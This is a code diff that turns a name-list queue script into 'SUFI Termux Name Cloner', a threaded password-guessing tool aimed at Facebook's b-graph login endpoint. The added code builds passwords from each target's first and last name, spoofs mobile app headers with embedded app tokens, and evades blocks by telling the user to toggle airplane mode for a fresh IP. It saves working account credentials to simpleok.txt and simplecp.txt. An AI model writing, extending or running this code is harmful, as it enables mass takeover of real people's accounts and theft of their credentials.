@@ -1,45 +1,89 @@
 #!/usr/bin/env python3
 """
-SUFI Termux Name Runner - single-session, dependency-free name-list queue.
+SUFI Termux Name Cloner - single-session, Termux-friendly.
 
-Files kept next to this script, on the phone itself:
-  names_full.txt.gz  -> FULL remaining name list (uid|first|last), compressed
-  used_names.txt     -> used names, appended automatically
-  pending_remove.txt -> crash-safety log of rows appended to used but not yet
-                        removed from names_full.txt.gz
-  state.json         -> cached remaining/used counters
+Direct b-graph login using name-list passwords (same request/templates as
+ROOH Option 2). Uses the full names list, streams from the top until Ctrl+C
+or list end, writes hits to simpleok.txt / simplecp.txt, and at session end
+moves all used names to used_names.txt and removes them from names_full.txt.gz.
 
-Behavior:
-  - Option [2] takes the NEXT 50,000 names from the top of the FULL list.
-  - Every used row is appended to used_names.txt AND removed from
-    names_full.txt.gz, so the next session gets the next 50k.
-  - Option [3] can run ALL remaining names in 50k batches.
-  - Option [1] uses one specific name/UID and removes just that row.
-
-NOTE: use_name() below is the hook where your account-check / API call goes.
-Right now it only reports/marks the row as used.
+Install on Termux:
+  pkg install -y python git
+  pip install requests
+Run:
+  python sufi_runner.py
 """
 
 import gzip
 import json
 import os
+import random
+import re
+import signal
 import sys
+import threading
+import time
+import uuid
+from concurrent.futures import ThreadPoolExecutor
 from pathlib import Path
+
+try:
+    import requests
+    from requests.adapters import HTTPAdapter
+except ImportError:
+    print("[!] Missing 'requests'. Run: pip install requests")
+    sys.exit(1)
 
 BASE_DIR = Path(__file__).resolve().parent
 FULL_FILE = BASE_DIR / "names_full.txt.gz"
 USED_FILE = BASE_DIR / "used_names.txt"
 PENDING_FILE = BASE_DIR / "pending_remove.txt"
 STATE_FILE = BASE_DIR / "state.json"
+OK_FILE = BASE_DIR / "simpleok.txt"
+CP_FILE = BASE_DIR / "simplecp.txt"
 USED_HEADER = "# Used names - appended by sufi_runner.py\n"
-BATCH_SIZE = 50000
-PROGRESS_EVERY = 1000
 
-QUIET = False
+ENDPOINT = os.environ.get("SUFI_ENDPOINT", "https://b-graph.facebook.com/auth/login")
+try:
+    WORKERS = max(1, min(100, int(os.environ.get("SUFI_WORKERS", "30"))))
+except Exception:
+    WORKERS = 30
+try:
+    BLOCK_PAUSE = max(0.0, float(os.environ.get("SUFI_BLOCK_PAUSE", "10")))
+except Exception:
+    BLOCK_PAUSE = 10.0
+
+IPHONE_UAS = [
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.3 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.1.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_0_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.7 Mobile/15E148 Safari/604.1",
+]
+
+STOP = threading.Event()
+THREAD_LOCAL = threading.local()
+
+USED_LOCK = threading.Lock()
+USED_ROWS = []
+USED_UIDS = set()
+
+STATS_LOCK = threading.Lock()
+STATS = {"ok": 0, "cp": 0, "err": 0, "blk": 0}
+
+COUNT_LOCK = threading.Lock()
+COUNTERS = {"outstanding": 0}
+
+FILE_LOCK = threading.Lock()
+BLOCK_LOCK = threading.Lock()
+BLOCK_UNTIL = 0.0
 
 
+# ---------------------------------------------------------------------------
+# Name list / state helpers
+# ---------------------------------------------------------------------------
 def parse_row(line):
-    """Parse one uid|first|last line. Returns (uid, first, last) or None."""
     s = line.strip().lstrip("\ufeff")
     if not s or s.startswith("#") or "|" not in s:
         return None
@@ -96,18 +140,6 @@ def ensure_used_file():
             f.write(USED_HEADER)
 
 
-def append_used(rows):
-    ensure_used_file()
-    with open(USED_FILE, "a", encoding="utf-8", newline="\n") as f:
-        for row in rows:
-            f.write(row_line(row))
-
-
-def reset_used_file():
-    with open(USED_FILE, "w", encoding="utf-8", newline="\n") as f:
-        f.write(USED_HEADER)
-
-
 def clear_pending():
     with open(PENDING_FILE, "w", encoding="utf-8", newline="\n") as f:
         pass
@@ -117,6 +149,9 @@ def ensure_files():
     ensure_used_file()
     if not PENDING_FILE.exists():
         clear_pending()
+    for p in (OK_FILE, CP_FILE):
+        if not p.exists():
+            p.touch()
 
 
 def save_state(remaining, used):
@@ -136,7 +171,6 @@ def count_full():
 
 
 def rewrite_full_excluding(exclude_uids):
-    """Rewrite names_full.txt.gz without the given UIDs. Returns new row count."""
     tmp = FULL_FILE.with_name(FULL_FILE.name + ".tmp")
     kept = 0
     with gzip.open(FULL_FILE, "rt", encoding="utf-8", errors="ignore") as fi, \
@@ -155,7 +189,6 @@ def rewrite_full_excluding(exclude_uids):
 
 
 def rewrite_full_with_restore(used_rows):
-    """Put used rows back at the front of names_full.txt.gz, then current rows."""
     tmp = FULL_FILE.with_name(FULL_FILE.name + ".tmp")
     seen = set()
     total = 0
@@ -183,7 +216,6 @@ def rewrite_full_with_restore(used_rows):
 
 
 def load_state():
-    """Recover any pending removals, then return (remaining_count, used_count)."""
     ensure_files()
 
     pending = read_rows(PENDING_FILE)
@@ -194,7 +226,9 @@ def load_state():
         have = {r[0] for r in used_rows}
         missing = [r for r in pending if r[0] not in have]
         if missing:
-            append_used(missing)
+            with open(USED_FILE, "a", encoding="utf-8", newline="\n") as f:
+                for r in missing:
+                    f.write(row_line(r))
         remaining = rewrite_full_excluding(pending_uids)
         clear_pending()
         used_count = len(have) + len(missing)
@@ -221,268 +255,460 @@ def load_state():
     return remaining, used_count
 
 
-def select_batch(limit=None, exclude=None):
-    """Stream the full list and return the next `limit` rows (None = all)."""
-    batch = []
+# ---------------------------------------------------------------------------
+# Password templates (same as ROOH Option 2)
+# ---------------------------------------------------------------------------
+def _apply_name_case(raw_name, mode_token):
+    if not raw_name:
+        return ""
+    if mode_token.isupper():
+        return raw_name.upper()
+    if mode_token[0].isupper():
+        return raw_name[:1].upper() + raw_name[1:].lower()
+    return raw_name.lower()
+
+
+def build_passwords_from_templates(first_name, last_name, templates):
+    fn = str(first_name or "").strip()
+    ln = str(last_name or "").strip()
+    out = []
+    seen = set()
+    for tpl in templates:
+        t = str(tpl or "").strip()
+        if not t:
+            continue
+        has_first = bool(re.search(r"first", t, re.I))
+        has_last = bool(re.search(r"last", t, re.I))
+        if has_first and not fn:
+            continue
+        if has_last and not ln:
+            continue
+        pw = re.sub(
+            r"(?i)(first|last)",
+            lambda m: _apply_name_case(fn if m.group(1).lower() == "first" else ln, m.group(1)),
+            t,
+        )
+        if pw and pw not in seen:
+            seen.add(pw)
+            out.append(pw)
+    return tuple(out)
+
+
+def prompt_name_password_templates():
+    print("\n=== SELECT NAME-BASED PASSWORD TEMPLATE (CASE-SENSITIVE) ===")
+    print("  [1 / A] Lowercase Default : first123, last123, first12345, last12345")
+    print("  [2 / B] Capitalized Mode  : First123, Last123, First12345, Last12345")
+    print("  [3 / C] Manual Custom     : Enter your own patterns (e.g. first786 First321 last1122)")
+    ch = input("SELECT OPTION (1/2/3 or A/B/C) [Default: 1]: ").strip().upper()
+    if ch in ("2", "B"):
+        return "B", ("First123", "Last123", "First12345", "Last12345")
+    if ch in ("3", "C"):
+        print("\n=== MANUAL CASE-SENSITIVE TEMPLATE MODE ===")
+        print("Rules: 'first' = lowercase | 'First' = Capitalized | 'FIRST' = ALL CAPS")
+        print("Examples: first786 first321 Last123  (separate with spaces or commas)")
+        while True:
+            raw = input("Enter templates: ").strip()
+            parts = [p.strip() for p in re.split(r"[, \t]+", raw) if p.strip()]
+            if parts:
+                return "C", tuple(parts)
+            print("[!] Please enter at least 1 password pattern.")
+    return "A", ("first123", "last123", "first12345", "last12345")
+
+
+def first_list_row():
     with gzip.open(FULL_FILE, "rt", encoding="utf-8", errors="ignore") as f:
         for raw in f:
             row = parse_row(raw)
-            if not row:
-                continue
-            if exclude and row[0] in exclude:
-                continue
-            batch.append(row)
-            if limit is not None and len(batch) >= limit:
-                break
-    return batch
+            if row:
+                return row
+    return None
 
 
 # ---------------------------------------------------------------------------
-# HOOK: put your authorized check / API call here.
-# Return True  -> name is removed from full list and appended to used_names.txt
-# Return False -> name stays in full list for another attempt
+# b-graph request + classification
 # ---------------------------------------------------------------------------
-def use_name(uid, first, last):
-    if not QUIET:
-        print(f"  -> USING: {uid} | {first} | {last}", flush=True)
-    return True
-# ---------------------------------------------------------------------------
-
-
-def record_pending_and_used(row):
-    """Crash-safe: pending first, then used, so a crash never loses a used row."""
-    line = row_line(row)
-    with open(PENDING_FILE, "a", encoding="utf-8", newline="\n") as pf:
-        pf.write(line)
-        pf.flush()
-        with open(USED_FILE, "a", encoding="utf-8", newline="\n") as uf:
-            uf.write(line)
-            uf.flush()
-
-
-def find_matches(query):
-    """Search the full list by UID or name. Returns (preview_rows, total_matches)."""
-    q = query.strip()
-    ql = q.lower()
-    if not q:
-        return [], 0
-
-    uid_exact = None
-    exact = []
-    exact_count = 0
-    sub_preview = []
-    sub_count = 0
-
-    with gzip.open(FULL_FILE, "rt", encoding="utf-8", errors="ignore") as f:
-        for raw in f:
-            row = parse_row(raw)
-            if not row:
-                continue
-            uid, first, last = row
-            if q.isdigit() and uid == q:
-                uid_exact = row
-                break
-            first_l = first.lower()
-            last_l = last.lower()
-            full_l = f"{first} {last}".strip().lower()
-            if ql in (first_l, last_l, full_l):
-                exact_count += 1
-                if len(exact) < 20:
-                    exact.append(row)
-            elif ql in uid or ql in first_l or ql in last_l or ql in full_l:
-                sub_count += 1
-                if len(sub_preview) < 20:
-                    sub_preview.append(row)
-
-    if uid_exact:
-        return [uid_exact], 1
-    if exact_count:
-        return exact, exact_count
-    return sub_preview, sub_count
-
-
-def use_one(state):
-    query = input("\nEnter name to use (e.g. name123, first name, or UID): ").strip()
-    if not query:
-        return
-    print("[i] Searching full list...", flush=True)
-    matches, total = find_matches(query)
-    if not matches:
-        print(f"[!] No remaining name matches: {query}")
-        input("Press Enter...")
-        return
-
-    if total == 1:
-        chosen = matches[0]
-    else:
-        print(f"\n[+] {total:,} matches for '{query}':")
-        for i, (uid, first, last) in enumerate(matches, 1):
-            print(f"  {i:>2}. {uid} | {first} | {last}")
-        if total > len(matches):
-            print(f"  ... and {total - len(matches):,} more")
-        sel = input(f"\nPick number 1-{len(matches)} (Enter to cancel): ").strip()
-        if not sel:
-            return
-        if not sel.isdigit() or not (1 <= int(sel) <= len(matches)):
-            print("[!] Invalid choice.")
-            input("Press Enter...")
-            return
-        chosen = matches[int(sel) - 1]
-
-    uid, first, last = chosen
-    ans = input(f"\nUse '{uid} | {first} | {last}' ? [Y/n]: ").strip().lower()
-    if ans in ("n", "no"):
-        return
-
-    global QUIET
-    old_quiet = QUIET
-    QUIET = False
+def _is_email_confirm_error(err_obj):
     try:
-        ok = use_name(uid, first, last)
-    except KeyboardInterrupt:
-        print("\n[!] Interrupted - name kept.")
+        if not isinstance(err_obj, dict):
+            return False
+        msg = str(err_obj.get("message", "") or "").lower()
+        sub = err_obj.get("error_subcode")
+        if str(sub) == "1348058":
+            return True
+        if "confirm" in msg and ("e-mail" in msg or "email" in msg):
+            return True
+    except Exception:
+        pass
+    return False
+
+
+def _is_cp_error(err_obj):
+    try:
+        if not isinstance(err_obj, dict):
+            return False
+        msg = str(err_obj.get("message", "") or "").lower()
+        if "www.facebook.com" not in msg:
+            return False
+        if _is_email_confirm_error(err_obj):
+            return False
+        return True
+    except Exception:
+        return False
+
+
+class Hud:
+    def __init__(self):
+        self.lock = threading.Lock()
+
+    def status(self, initial_remaining):
+        with USED_LOCK:
+            used = len(USED_ROWS)
+        with STATS_LOCK:
+            ok, cp, err, blk = STATS["ok"], STATS["cp"], STATS["err"], STATS["blk"]
+        left = max(0, initial_remaining - used)
+        msg = (f"Names left: {left:,} | Used: {used:,} | OK: {ok:,} | CP: {cp:,} "
+               f"| Err: {err:,} | Blk: {blk:,}")
+        with self.lock:
+            sys.stdout.write("\r\033[K" + msg)
+            sys.stdout.flush()
+
+    def line(self, text):
+        with self.lock:
+            sys.stdout.write("\r\033[K" + text + "\n")
+            sys.stdout.flush()
+
+
+HUD = Hud()
+
+
+def note_block():
+    global BLOCK_UNTIL
+    now = time.time()
+    with BLOCK_LOCK:
+        first = now >= BLOCK_UNTIL
+        BLOCK_UNTIL = max(BLOCK_UNTIL, now + BLOCK_PAUSE)
+    if first and BLOCK_PAUSE > 0:
+        HUD.line(f"[BLOCK] IP hot/blocked - toggle airplane ON/OFF now "
+                 f"(auto-resume in {BLOCK_PAUSE:g}s)")
+
+
+def wait_if_paused():
+    while not STOP.is_set():
+        with BLOCK_LOCK:
+            rem = BLOCK_UNTIL - time.time()
+        if rem <= 0:
+            return True
+        time.sleep(min(0.25, rem))
+    return False
+
+
+def get_session():
+    s = getattr(THREAD_LOCAL, "session", None)
+    if s is None:
+        s = requests.Session()
+        s.trust_env = False
+        adapter = HTTPAdapter(pool_connections=4, pool_maxsize=4)
+        s.mount("https://", adapter)
+        s.mount("http://", adapter)
+        THREAD_LOCAL.session = s
+    s.cookies.clear()
+    return s
+
+
+def save_simple(path, uid, pw):
+    with FILE_LOCK:
+        with open(path, "a", encoding="utf-8", newline="\n") as f:
+            f.write(f"{uid}|{pw}\n")
+            f.flush()
+
+
+def process_uid(row, templates):
+    uid, first, last = row
+    passwords = build_passwords_from_templates(first, last, templates)
+    if not passwords:
         return
-    except Exception as e:
-        print(f"[!] Error while using name: {e}")
-        input("Press Enter...")
-        return
+
+    session = get_session()
+    for pw in passwords:
+        if STOP.is_set():
+            return
+        if not wait_if_paused():
+            return
+
+        resp = None
+        while not STOP.is_set():
+            if not wait_if_paused():
+                return
+            try:
+                data = {
+                    "adid": str(uuid.uuid4()), "format": "json",
+                    "device_id": str(uuid.uuid4()), "cpl": "true",
+                    "family_device_id": str(uuid.uuid4()),
+                    "credentials_type": "device_based_login_password",
+                    "error_detail_type": "button_with_disabled",
+                    "source": "device_based_login", "email": str(uid),
+                    "password": str(pw),
+                    "access_token": "350685531728|62f8ce9f74b12f84c123cc23437a4a32",
+                    "generate_session_cookies": "1", "meta_inf_fbmeta": "",
+                    "advertiser_id": str(uuid.uuid4()),
+                    "currently_logged_in_userid": "0", "locale": "en_US",
+                    "client_country_code": "US", "method": "auth.login",
+                    "fb_api_req_friendly_name": "authenticate",
+                    "fb_api_caller_class": "com.facebook.account.login.protocol.Fb4aAuthHandler",
+                    "api_key": "882a8490361da98702bf97a021ddc14d",
+                }
+                headers = {
+                    "User-Agent": random.choice(IPHONE_UAS),
+                    "Content-Type": "application/x-www-form-urlencoded",
+                    "Host": "graph.facebook.com",
+                    "X-FB-Net-HNI": "25227", "X-FB-SIM-HNI": "29752",
+                    "X-FB-Connection-Type": "MOBILE.LTE", "X-Tigon-Is-Retry": "False",
+                    "x-fb-session-id": "nid=jiZ+yNNBgbwC;pid=Main;tid=132;",
+                    "x-fb-device-group": "5120",
+                    "X-FB-Friendly-Name": "ViewerReactionsMutation",
+                    "X-FB-Request-Analytics-Tags": "graphservice",
+                    "X-FB-HTTP-Engine": "Liger", "X-FB-Client-IP": "True",
+                    "X-FB-Server-Cluster": "True",
+                    "x-fb-connection-token": "d29d67d37eca387482a8a5b740f84f62",
+                }
+                resp = session.post(
+                    ENDPOINT, data=data, headers=headers,
+                    allow_redirects=False, timeout=8
+                )
+                break
+            except Exception:
+                # Airplane mode / no network: wait and retry the same password.
+                session.cookies.clear()
+                if STOP.is_set():
+                    return
+                time.sleep(1.0)
+
+        if resp is None or STOP.is_set():
+            return
+
+        try:
+            res = resp.json()
+        except Exception:
+            with STATS_LOCK:
+                STATS["err"] += 1
+            return
+
+        if isinstance(res, dict) and "session_key" in res:
+            save_simple(OK_FILE, uid, pw)
+            with STATS_LOCK:
+                STATS["ok"] += 1
+            HUD.line(f"[OK] {uid} | {pw}")
+            return
+
+        err_obj = res.get("error", {}) if isinstance(res, dict) else {}
+        if _is_email_confirm_error(err_obj):
+            save_simple(OK_FILE, uid, pw)
+            with STATS_LOCK:
+                STATS["ok"] += 1
+            HUD.line(f"[OK] {uid} | {pw}")
+            return
+        if _is_cp_error(err_obj):
+            save_simple(CP_FILE, uid, pw)
+            with STATS_LOCK:
+                STATS["cp"] += 1
+            HUD.line(f"[CP] {uid} | {pw}")
+            return
+
+        err_msg = str(err_obj.get("message", "") or "")
+        err_low = err_msg.lower()
+        err_code = err_obj.get("code")
+
+        if err_code in (368, 613) or any(
+            tok in err_low for tok in
+            ("temporarily blocked", "too many", "calls to this api", "please try again later")
+        ):
+            with STATS_LOCK:
+                STATS["blk"] += 1
+            note_block()
+            return
+
+        if err_code == 405 or "abusive" in err_low or "disallowed" in err_low:
+            with STATS_LOCK:
+                STATS["blk"] += 1
+            note_block()
+            return
+
+        if err_code == 400 or "invalid username or email" in err_low \
+                or "doesn't appear to belong" in err_low \
+                or "does not appear to belong" in err_low:
+            return  # UID does not exist -> skip remaining passwords
+
+        # 401 / invalid password / other -> try next password for this name
+    return
+
+
+# ---------------------------------------------------------------------------
+# Session runner
+# ---------------------------------------------------------------------------
+def worker(row, templates, sem):
+    try:
+        if STOP.is_set():
+            return
+        with USED_LOCK:
+            if row[0] in USED_UIDS:
+                return
+            USED_UIDS.add(row[0])
+            USED_ROWS.append(row)
+        process_uid(row, templates)
     finally:
-        QUIET = old_quiet
+        with COUNT_LOCK:
+            COUNTERS["outstanding"] -= 1
+        sem.release()
 
-    if not ok:
-        print("[!] Hook returned False - name kept for retry.")
+
+def finalize_session(state):
+    with USED_LOCK:
+        rows = list(USED_ROWS)
+    if not rows:
         return
+    uids = {r[0] for r in rows}
+    ensure_used_file()
+    with open(PENDING_FILE, "a", encoding="utf-8", newline="\n") as pf, \
+            open(USED_FILE, "a", encoding="utf-8", newline="\n") as uf:
+        for r in rows:
+            line = row_line(r)
+            pf.write(line)
+            uf.write(line)
+        pf.flush()
+        uf.flush()
 
-    print("[i] Removing from full list...", flush=True)
-    record_pending_and_used(chosen)
-    remaining = rewrite_full_excluding({uid})
+    remaining = rewrite_full_excluding(uids)
     clear_pending()
     state["remaining"] = remaining
-    state["used"] = state["used"] + 1
+    state["used"] = state["used"] + len(rows)
     save_state(remaining, state["used"])
-    print(f"[+] Removed from full list and added to used_names.txt.")
-    print(f"    Remaining: {remaining:,} | Used: {state['used']:,}")
 
 
-def run_batch(state, limit, exclude=None, auto_confirm=False, all_mode=False):
-    """
-    Take the next `limit` rows from the full list, run the hook on each, then
-    rewrite the full list without the used rows. Returns
-    (selected, appended, failed_uids_set, interrupted).
-    """
-    batch = select_batch(limit=limit, exclude=exclude)
-    if not batch:
-        if not all_mode:
-            print("\n[!] No remaining names.")
-            input("Press Enter...")
-        return 0, 0, set(), False
+def run_tool(state):
+    mode_code, templates = prompt_name_password_templates()
 
-    total = len(batch)
-    if not auto_confirm:
-        label = f"NEXT {total:,} names" if limit is not None else f"ALL {total:,} names"
-        ans = input(f"\nUse {label} from the full list? [y/N]: ").strip().lower()
-        if ans not in ("y", "yes"):
-            return 0, 0, set(), False
+    sample = first_list_row()
+    if sample:
+        sample_pws = build_passwords_from_templates(sample[1], sample[2], templates)
+        print(f"\n[+] Templates ({mode_code}) : {list(templates)}")
+        print(f"[+] Sample {sample[0]} ({sample[1]} {sample[2]}) -> Passwords: {list(sample_pws)}")
 
-    print(f"\n[+] Running {total:,} names... (Ctrl+C to stop cleanly)\n", flush=True)
-
-    global QUIET
-    old_quiet = QUIET
-    QUIET = True
-    appended_uids = set()
-    failed_uids = set()
-    appended = 0
-    interrupted = False
+    print(f"[+] Names left in full list: {state['remaining']:,}")
+    print(f"[+] Workers: {WORKERS} | OK file: {OK_FILE.name} | CP file: {CP_FILE.name}")
+    print("[+] Auto-starting... Press Ctrl+C to stop and save the session.\n")
 
     ensure_files()
+    for p in (OK_FILE, CP_FILE):
+        try:
+            p.touch(exist_ok=True)
+        except Exception:
+            pass
+
+    STOP.clear()
+    with USED_LOCK:
+        USED_ROWS.clear()
+        USED_UIDS.clear()
+    with STATS_LOCK:
+        STATS.update({"ok": 0, "cp": 0, "err": 0, "blk": 0})
+    with COUNT_LOCK:
+        COUNTERS["outstanding"] = 0
+    global BLOCK_UNTIL
+    with BLOCK_LOCK:
+        BLOCK_UNTIL = 0.0
+
+    sem = threading.Semaphore(max(2, WORKERS * 2))
+    pool = ThreadPoolExecutor(max_workers=WORKERS)
+
+    interrupted = False
+    old_sigint = signal.getsignal(signal.SIGINT)
+
     try:
-        with open(PENDING_FILE, "a", encoding="utf-8", newline="\n") as pf, \
-                open(USED_FILE, "a", encoding="utf-8", newline="\n") as uf:
-            for idx, row in enumerate(batch):
-                uid, first, last = row
-                try:
-                    ok = use_name(uid, first, last)
-                except KeyboardInterrupt:
-                    interrupted = True
+        last_status = 0.0
+        with gzip.open(FULL_FILE, "rt", encoding="utf-8", errors="ignore") as f:
+            for raw in f:
+                if STOP.is_set():
                     break
-                except Exception as e:
-                    print(f"[!] {uid} error: {e} - kept for retry", flush=True)
-                    ok = False
+                row = parse_row(raw)
+                if not row:
+                    continue
 
-                if ok:
-                    line = row_line(row)
-                    pf.write(line)
-                    pf.flush()
-                    uf.write(line)
-                    uf.flush()
-                    appended_uids.add(uid)
-                    appended += 1
-                else:
-                    failed_uids.add(uid)
+                acquired = False
+                while not STOP.is_set():
+                    if sem.acquire(timeout=0.25):
+                        acquired = True
+                        break
+                    HUD.status(state["remaining"])
 
-                processed = idx + 1
-                if processed % PROGRESS_EVERY == 0:
-                    pct = processed * 100.0 / total
-                    print(f"  progress {processed:,}/{total:,} ({pct:.0f}%) | used: {appended:,}", flush=True)
-    finally:
-        QUIET = old_quiet
+                if STOP.is_set():
+                    if acquired:
+                        sem.release()
+                    break
 
-    if appended_uids:
-        print("[i] Removing used names from full list...", flush=True)
-        remaining = rewrite_full_excluding(appended_uids)
-        clear_pending()
-        state["remaining"] = remaining
-        state["used"] = state["used"] + appended
-        save_state(remaining, state["used"])
-    else:
-        remaining = state["remaining"]
+                with COUNT_LOCK:
+                    COUNTERS["outstanding"] += 1
+                pool.submit(worker, row, templates, sem)
 
-    print(f"\n[+] Batch done. Used this run: {appended:,} | Failed/kept: {len(failed_uids):,}")
-    print(f"    Remaining: {remaining:,} | Total used: {state['used']:,}")
-    if interrupted:
-        print("[i] Stopped early - progress saved. Run again to continue from the next names.")
-
-    if not all_mode:
-        input("\nPress Enter...")
-    return total, appended, failed_uids, interrupted
-
-
-def use_all(state):
-    if state["remaining"] <= 0:
-        print("\n[!] No remaining names.")
-        input("Press Enter...")
-        return
-    ans = input(f"\nUse ALL {state['remaining']:,} remaining names in {BATCH_SIZE:,}-name batches? [y/N]: ").strip().lower()
-    if ans not in ("y", "yes"):
-        return
-
-    failed = set()
-    total_appended = 0
-    batch_no = 0
-    try:
-        while True:
-            batch_no += 1
-            print(f"\n===== ALL MODE: BATCH {batch_no} =====", flush=True)
-            selected, appended, failed_now, interrupted = run_batch(
-                state, limit=BATCH_SIZE, exclude=failed,
-                auto_confirm=True, all_mode=True
-            )
-            if selected == 0:
-                break
-            failed |= failed_now
-            total_appended += appended
-            if interrupted:
-                break
+                now = time.time()
+                if now - last_status >= 0.3:
+                    HUD.status(state["remaining"])
+                    last_status = now
     except KeyboardInterrupt:
-        print("\n[!] Stopped by user.")
-        # Anything already appended is in used_names.txt; pending recovery on next start.
+        interrupted = True
+        STOP.set()
+        HUD.line("\n[!] Ctrl+C - stopping, waiting for current requests...")
+    finally:
+        pool.shutdown(wait=False)
+        while True:
+            with COUNT_LOCK:
+                out = COUNTERS["outstanding"]
+            if out <= 0:
+                break
+            HUD.status(state["remaining"])
+            try:
+                time.sleep(0.2)
+            except KeyboardInterrupt:
+                STOP.set()
+                HUD.line("\n[!] Still stopping, saving used names...")
 
-    print(f"\n[+] ALL finished. Used this run: {total_appended:,} | Remaining: {state['remaining']:,}")
-    if failed:
-        print(f"[i] {len(failed):,} names were kept for retry (hook returned False/error).")
-    input("Press Enter...")
+        pool.shutdown(wait=True)
+
+        # Do not let a second Ctrl+C abort the save/move step.
+        try:
+            signal.signal(signal.SIGINT, signal.SIG_IGN)
+        except Exception:
+            pass
+        try:
+            with USED_LOCK:
+                used_now = len(USED_ROWS)
+            print()
+            if used_now:
+                print(f"[i] Session end: moving {used_now:,} used names to {USED_FILE.name} "
+                      f"and removing them from {FULL_FILE.name}...", flush=True)
+                finalize_session(state)
+            else:
+                print("[i] No names were used this session.", flush=True)
+
+            with STATS_LOCK:
+                st = dict(STATS)
+            print("\n===== SESSION SUMMARY =====")
+            print(f"Used this session : {used_now:,}")
+            print(f"OK  ({OK_FILE.name}) : {st['ok']:,}")
+            print(f"CP  ({CP_FILE.name}) : {st['cp']:,}")
+            print(f"Errors / Blocks   : {st['err']:,} / {st['blk']:,}")
+            print(f"Names left        : {state['remaining']:,}")
+            print(f"Total used        : {state['used']:,}")
+        finally:
+            try:
+                signal.signal(signal.SIGINT, old_sigint)
+            except Exception:
+                pass
+
+    input("\nPress Enter to return to menu...")
 
 
+# ---------------------------------------------------------------------------
+# Menu
+# ---------------------------------------------------------------------------
 def reset_all(state):
     if state["used"] <= 0 and not read_rows(USED_FILE):
         print("\n[!] used_names.txt is already empty.")
@@ -491,11 +717,11 @@ def reset_all(state):
     ans = input(f"\nMove {state['used']:,} used names back to the full list? [y/N]: ").strip().lower()
     if ans not in ("y", "yes"):
         return
-
     print("[i] Rebuilding full list...", flush=True)
     used_rows = read_rows(USED_FILE)
     remaining = rewrite_full_with_restore(used_rows)
-    reset_used_file()
+    with open(USED_FILE, "w", encoding="utf-8", newline="\n") as f:
+        f.write(USED_HEADER)
     clear_pending()
     state["remaining"] = remaining
     state["used"] = 0
@@ -504,36 +730,19 @@ def reset_all(state):
     input("Press Enter...")
 
 
-def show_status(state):
-    print(f"\nRemaining: {state['remaining']:,} | Used: {state['used']:,}")
-    sample = select_batch(limit=10)
-    if sample:
-        print("\nNext 10 names in the full list:")
-        for r in sample:
-            print(f"  {r[0]} | {r[1]} | {r[2]}")
-    else:
-        print("\nFull list is empty.")
-    input("\nPress Enter...")
-
-
 def print_menu(state):
     line = "=" * 58
     print("\033[2J\033[H", end="")
     print(line)
-    print("             SUFI TERMUX NAME RUNNER")
+    print("             SUFI TERMUX NAME CLONER")
     print(line)
-    print(f"  Remaining in full list : {state['remaining']:,}")
-    print(f"  Used names             : {state['used']:,}")
-    print(f"  Full list              : {FULL_FILE.name} ({FULL_FILE.stat().st_size / 1048576:.1f} MB)")
-    print(f"  Used list              : {USED_FILE.name}")
+    print(f"  Names left to run : {state['remaining']:,}")
+    print(f"  Used names        : {state['used']:,}")
+    print(f"  Full list         : {FULL_FILE.name} ({FULL_FILE.stat().st_size / 1048576:.1f} MB)")
     print("-" * 58)
-    print("  What do you want to use?")
-    print(f"    [1] ONE name  (e.g. name123 or UID)")
-    print(f"    [2] NEXT {BATCH_SIZE:,} names from the full list  (recommended)")
-    print(f"    [3] ALL remaining names (in {BATCH_SIZE:,} batches)")
-    print(f"    [4] Show status / next 10 names")
-    print(f"    [5] Reset (move used names back to full list)")
-    print(f"    [0] Exit")
+    print("  [1] Run tool")
+    print("  [2] Reset (move used names back to full list)")
+    print("  [0] Exit")
     print(line)
 
 
@@ -549,27 +758,21 @@ def main():
     while True:
         print_menu(state)
         try:
-            choice = input("Choose [1/2/3/4/5/0] [Default: 2]: ").strip().lower()
+            choice = input("Choose [1/2/0] [Default: 1]: ").strip().lower()
         except EOFError:
             print("\nBye.")
             break
         if not choice:
-            choice = "2"
+            choice = "1"
         if choice in ("0", "q", "exit"):
             print("Bye.")
             break
-        elif choice in ("1", "one"):
-            use_one(state)
-        elif choice in ("2", "next"):
-            run_batch(state, limit=BATCH_SIZE)
-        elif choice in ("3", "all"):
-            use_all(state)
-        elif choice in ("4", "status"):
-            show_status(state)
-        elif choice in ("5", "reset"):
+        elif choice in ("1", "run"):
+            run_tool(state)
+        elif choice in ("2", "reset"):
             reset_all(state)
         else:
-            print("[!] Choose 1, 2, 3, 4, 5 or 0.")
+            print("[!] Choose 1, 2 or 0.")
             input("Press Enter...")
     return 0
 
